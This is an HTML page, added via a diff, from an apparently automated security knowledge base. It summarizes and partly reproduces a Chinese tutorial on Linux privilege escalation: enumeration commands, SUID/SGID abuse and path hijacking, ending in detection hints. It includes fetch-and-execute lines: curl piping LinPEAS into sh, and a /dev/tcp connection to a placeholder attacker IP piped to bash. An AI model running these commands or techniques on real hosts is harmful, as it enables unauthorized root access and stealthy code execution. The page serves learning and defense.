@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Linux 权限提升 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Linux 权限提升</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：Linux 权限提升（Privilege Escalation）</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-04
+ · 作者：mimi · <a href="https://xz.aliyun.com/news/92250" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">WEB安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">该文章是一篇系统性的 Linux 本地权限提升技术文章，完整匹配标签库中主机安全类别下的「权限提升」子标签。文章原始标签为「WEB安全」，但正文内容与 Web 安全无关，实际聚焦于攻击者获取 Linux 主机低权限初始立足点（如 Webshell、低权限账户）后如何提升至 root 或特权组权限。
+
+一、攻击原理
+文章核心围绕 Linux UGO（User/Group/Other）权限模型的设计特性与配置失误展开，主要利用路径包括：
+1. SUID/SGID 机制滥用：SUID（权限位 4000）使进程在执行时临时获得文件属主身份，属主为 root 的 SUID 程序存在命令注入、环境变量劫持、共享库注入等漏洞时等同于临时 root 权限；SGID（权限位 2000）作用于文件时继承属组权限（如 shadow 组可读取 /etc/shadow 密码哈希进行离线破解），作用于目录时新文件自动继承特权属组。
+2. 内核权限检查机制：文章深入解析了 RUID/EUID/SUID 三个 UID 及对应三个 GID 的底层语义——内核做权限检查时只看 EUID，SUID（Saved Set-UID）作为 EUID 的存档点支持特权/非特权切换，这是理解提权后权限保持（如 bash -p 阻止降权）的关键。
+3. Shell 降权机制绕过：bash 启动时检测 SUID/SGID 运行方式并默认降权（EUID 回落至 RUID），-p 参数可阻止降权；dash 旧版本不降权，Debian/Ubuntu 默认 /bin/sh 指向 dash。文章还系统对比了 system/popen/execve/execlp/dlopen 等命令执行函数是否经过 shell、是否搜索 PATH、是否可被劫持的差异。
+
+二、攻击详情
+1. 信息收集与枚举：提权第一步，涵盖系统信息、用户身份、sudo -l、进程服务、网络状态、SUID/SGID 文件搜索、Capabilities、ACL、定时任务、NFS 共享、MOTD 脚本等向量；自动化工具包括 LinPEAS（支持 curl 管道不落地执行）、LinEnum、linux-exploit-suggester、linuxprivchecker.py、unix-privesc-check；目标无 curl/wget 时利用 nc + /dev/tcp 实现不落地执行。
+2. SUID 利用细分技术：
+- SUID 二进制功能利用：结合 GTFOBins 数据库；文中实例通过 strings/objdump 逆向分析非标准 SUID 文件 /var/lib/rpm/Database，发现 setuid+system 调用后使用 -z 参数直接获取 root shell。
+- SUID 共享库路径劫持：利用 DT_RPATH 指向可写目录或相对路径 dlopen 加载，在恶意 .so 构造函数中执行 setuid(0)+system(&#34;/bin/bash -p&#34;)；文章区分了 root SUID（可 setuid(0) 全改三 UID）与普通用户 SUID（需用 execl 直接 execve 绕过 shell 降权）两种场景。
+- SUID PATH 劫持：程序内部使用相对路径调用命令时，将恶意脚本目录前置到 PATH。
+- Bash 函数劫持（Bash &lt; 4.2）：定义函数名为绝对路径，shell 解析时优先执行同名函数。
+- PS4 注入（Bash &lt; 4.4）：利用 xtrace 模式下 PS4 变量的命令替换语法，在 SUID 程序以 root 身份调用 bash 时执行任意命令，条件严苛（目标需内部调用 bash 且未清理环境变量）。
+3. SGID 利用：文件场景通过 PATH 劫持相对路径 cat 程序获得 shadow 组权限；目录场景利用特权组 SGID 目录中的 TOCTOU 竞态条件，配合 inotifywait 监控临时文件创建并在写入与读取间隙替换恶意内容。
+4. Sticky Bit：本身非提权手段，但全局可写目录缺失 Sticky Bit 时可实施竞态条件或符号链接攻击。
+5. SUDO 配置利用：sudo 权限由 /etc/sudoers 集中管理，配置错误或过于宽松的规则（如 NOPASSWD）是最常见提权路径之一（正文在此处截断）。
+
+三、攻击特征
+1. 前置条件：攻击者已具备目标主机低权限执行能力（如 Webshell、低权限运维账户），属于后渗透阶段而非初始入侵。
+2. 攻击本质：主要利用系统配置失误（危险 SUID/SGID、错误权限位、宽松 sudo 规则）而非内存破坏类漏洞，符合配置缺陷驱动的提权特征。
+3. 凭据获取路径：文章开篇即归纳三类提权思路——低权限修改高权限执行的可执行脚本、低权限用户输入/存储高权限凭据、在权限体系上层（内存）捕获/修改凭据。
+4. 隐蔽性特征：大量使用不落地执行技巧（curl 管道、nc + /dev/tcp），降低文件系统痕迹。
+5. 防御启示：该文章同时为防御方提供了检测基线——监控异常 SUID 文件创建、SUID 程序的异常子进程（bash -p）、PATH/LD 环境变量篡改、sudoers 配置审计、特权目录竞态条件等，与主机威胁检测（如恶意进程检测）存在天然的攻防对应关系，但文章本身视角为攻击技术汇编，核心匹配点为权限提升。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:25:33</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>Linux 权限提升（Privilege Escalation）</p>
+    <div class="analysis" style="white-space:pre-wrap;">Linux 权限提升（Privilege Escalation）
+低权限修改可执行脚本，高权限执行
+用户行为：低权限运维人员也会输入/储存高权限凭据
+超越权限体系，在其上层（如内存）捕获/修改凭据等信息
+——出自 redteamnotes
+信息收集与枚举
+信息收集是提权的第一步，也是最关键的一步。提权路径往往隐藏在海量配置细节中，只有系统性检查每个向量，才能找到突破口。以下命令按功能分类，可以根据具体路径再详细枚举。
+系统基本信息
+hostnamectl # 主机名、操作系统、内核版本
+uname -a # 内核版本详细信息
+cat /etc/os-release # 操作系统发行版
+cat /etc/issue # 登录前提示（可能含系统信息）
+lscpu # 系统架构
+用户与身份
+id # 当前用户 UID/GID/所属组
+whoami # 当前用户名
+w / who # 当前登录的用户
+last # 最近登录记录
+cat /etc/passwd # 所有用户列表
+cat /etc/group # 所有用户组
+sudo 权限
+sudo -l # 查看当前用户可执行的 sudo 命令
+进程与服务
+ps -ef # 所有进程（全格式）
+ps axjf # 进程树（看父子关系）
+top -b -n1 | head -20 # 资源占用 Top 进程
+systemctl list-units --type=service # 运行中的服务
+网络信息
+ip a / ifconfig # 网络接口
+netstat -antp # 所有 TCP 连接与监听
+netstat -anup # 所有 UDP 连接
+netstat -tlnp # 仅 TCP 监听端口
+ss -tlnp # 同上（更现代）
+cat /etc/hosts # 主机映射
+arp -a # ARP 缓存
+文件系统权限搜索
+find / -perm -4000 -type f 2&gt;/dev/null # SUID 文件
+find / -perm -2000 -type f 2&gt;/dev/null # SGID 文件
+find / -perm -o=w -type f 2&gt;/dev/null # Other 可写
+Capabilities 与 ACL
+getcap -r / 2&gt;/dev/null # 递归查找所有 Capabilities
+capsh --print # 当前进程 Capabilities
+getfacl -s -R / 2&gt;/dev/null # ACL文件
+定时任务
+crontab -l # 当前用户的定时任务
+cat /etc/crontab # 系统级定时任务
+ls -la /etc/cron.d/ # cron.d 目录
+ls -la /etc/cron.daily/ /etc/cron.hourly/ /etc/cron.weekly/ /etc/cron.monthly/
+其他关键检查
+cat /etc/exports # NFS 共享配置
+cat /etc/fstab # 文件系统挂载
+mount # 当前挂载信息
+ls -la /etc/update-motd.d/ # MOTD 脚本
+find / -name &#34;*.log&#34; -writable 2&gt;/dev/null # 可写日志
+自动化枚举
+LinPEAS
+最全面，持续更新，颜色标记风险等级
+curl -L linpeas.sh | sh
+（不落地执行）
+LinEnum
+经典，输出结构清晰，适合快速扫描
+./LinEnum.sh
+linux-exploit-suggester
+专注内核漏洞，匹配已知 CVE
+./linux-exploit-suggester.sh
+linuxprivchecker.py
+Python 编写，检查全面
+python linuxprivchecker.py
+unix-privesc-check
+检查常见配置错误
+./unix-privesc-check standard
+不落地执行技巧
+：目标没有 curl/wget 时，用 nc 本地起服务，远程目标用 /dev/tcp 连接。
+攻击者机器
+nc -lvnp 80 &lt; linpeas.sh
+目标机器
+exec 3&lt;&gt;/dev/tcp/&lt;攻击者IP&gt;/80; cat &lt;&amp;3 | bash
+UGO 权限模型
+Linux 系统中的每一个文件和目录都拥有三组权限，分别对应三类主体：
+U（User，文件 所有者）、G（Group，文件所属用户组）和 O（Other，其他所有用户）。
+每组权限包含三个 基本属性：读（r）、写（w）和执行（x）。
+这种模型是 Linux 安全体系的基础，也是提权攻击的首要切入点。理解 UGO 的关键在于：一旦权限配置出现失误，就可能被攻击者利用，从而获得远超当前身份的系统权限。
+U（User）权限
+这类攻击的核心目标是查找属主为 root 且设置了 SUID 位的可执行文件。
+当一个文件拥有 SUID 权限时，无论谁执行它，进程都会临时获得文件属主（通常是 root）的身份。
+find / -perm -4000 -type f 2&gt;/dev/null
+G（Group）权限
+当前用户可能恰好属于某个特权组，而这个组对敏感文件（如 /etc/shadow）拥有读取权限。
+例如，shadow 组的成员可以读取 /etc/shadow 文件中的密码哈希，进而通过离线暴力破解获取其他用户（包括 root）的明文密码。
+此外，如果某个特权组对系统配置文件或脚本拥有写权限，攻击者就能修改这些文件，等待高权限用户或系统服务触发执行。
+id
+find / -group &lt;你的组名&gt; -perm -g=w -type f 2&gt;/dev/null
+O（Other）权限过高
+当文件的 Other 权限位被设置为可写时，系统上 的任何用户都能修改该文件。常见的危险场景包括：计划任务脚本（cron job）全局可写、系统服务配置文件全局可写等。
+攻击者只需修改这些文件的内容，等待系统或管理员触发执行，就能获得高权限。
+find / -writable -type f 2&gt;/dev/null
+SUID（Set User ID）
+SUID 是 Linux 权限系统中一个极为特殊且关键的机制，权限位为 4000。
+当一个可执行文件设置了 SUID 位后，任何人执行它时，进程都会临时获得该文件属主的身份，而非执行者自身的身份。
+这意味着属主为 root 的 SUID 文件，普通用户执行时就相当于临时拥有了 root 权限。
+在 ls -l 输出中，SUID 的标识是所有者执行权限位上的 s 字符（如 -rwsr-xr-x）。
+如果所有者本身没有执行权限，则显示为大写 S（如 -rwSr-xr-x），这通常意味着配置错误，SUID 位
+无法实际生效。
+提权意义
+：如果能找到一个属主为 root（只要是身份高于当前用户的，都值得尝试） 的 SUID 程序，且该程序存在可利用的漏洞（命令注入、环境变量劫持、共享库注入等），就等于暂时拥有了 root 权限。
+这里还需要铺垫一下，下面
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
